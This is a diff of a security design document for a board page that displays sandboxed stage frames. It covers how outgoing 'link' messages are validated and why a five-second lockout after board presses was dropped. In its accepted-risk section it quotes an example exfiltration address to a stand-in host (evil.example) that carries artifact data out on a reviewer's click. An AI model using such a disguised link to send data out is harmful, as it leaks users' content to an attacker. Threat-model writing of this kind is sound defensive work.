@@ -646,9 +646,8 @@ board page as a `link` message, which the page opens in a new tab **at once**. T
 the only way anything a stage supplies ever leaves the machine, so the page validates before it
 opens: at most 4096 characters, **parsed** by `new URL` rather than pattern-matched, `http:` or
 `https:` only, and accepted only from a genuine stage (origin `null`, then `event.source`
-re-derived from the live DOM), like every other message on that channel, only while that
-stage's frame holds the page's focus, and not in the five seconds after a press or a key on the
-board itself. Every other scheme
+re-derived from the live DOM), like every other message on that channel, and only while that
+stage's frame holds the page's focus. Every other scheme
 (`javascript:`, `file:`, `data:`, a relative path) opens nothing and navigates nothing.
 
 The tab is opened by the board page rather than from inside the frame: the sandbox keeps
@@ -659,16 +658,17 @@ frame gives the frame the focus and the ancestor document its user activation, s
 the popup blocker lets through.
 
 The blocker alone does not tell that click from a script's own `link`: a press anywhere activates the
-page for up to five seconds. The focus rule leaves out a frame the reader is not in, and the five
-seconds a frame whose script takes the focus on its own after a press on the board. The cost is a
-link clicked that soon after a press on the board, which opens on a second click. What both leave is
-a press inside the frame itself: that stage's script can open a tab on one that was on no link, one
-for each such press.
+page for up to five seconds. The focus rule refuses a frame that does not have the focus. Two ways
+stay open, one tab for each press. A frame that takes the focus by its own script, within the seconds a
+press on the board lends, can open one. So can the script of the frame that has the focus, on a press
+that was on no link; full size and Show give the picture or the step on screen the focus, so that its
+keys work. Refusing every link for those seconds would close the first, and was turned down: a link
+clicked soon after a press on the board would do nothing, and say nothing of why.
 
 **The risk this accepts**: an address is a channel. A hostile stage script can read nothing
 outside its own document, but it can compose `https://evil.example/?d=<whatever the artifact
 itself carries>`, dress it as an ordinary link, and have that address open on the reviewer's
-click, or on another press inside its frame, before they read where it went. The address is not shown or confirmed first, by decision:
+click, or on another press as above, before they read where it went. The address is not shown or confirmed first, by decision:
 Chrome's own hover bubble already names a link's target, and the artifacts this board shows are
 the ones its own agent authored. A strip showing the full address with Open and Dismiss was
 built and reverted for that reason; what it cost was one extra click per link. `PROTOCOL.md`,
